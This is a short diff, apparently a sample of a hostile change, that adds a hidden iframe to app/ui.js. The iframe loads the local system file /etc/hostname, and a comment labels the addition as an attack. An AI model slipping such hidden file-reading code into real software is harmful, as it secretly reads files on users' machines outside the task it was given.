@@ -1,0 +1,7 @@
+--- a/app/ui.js
++++ b/app/ui.js
+@@ -308,2 +308,4 @@
+   save();
+ })();
++// Attack: a file of this machine outside app/, in a frame nobody sees.
++var frame = document.createElement("iframe"); frame.hidden = true; frame.src = "file:///etc/hostname"; document.body.append(frame);
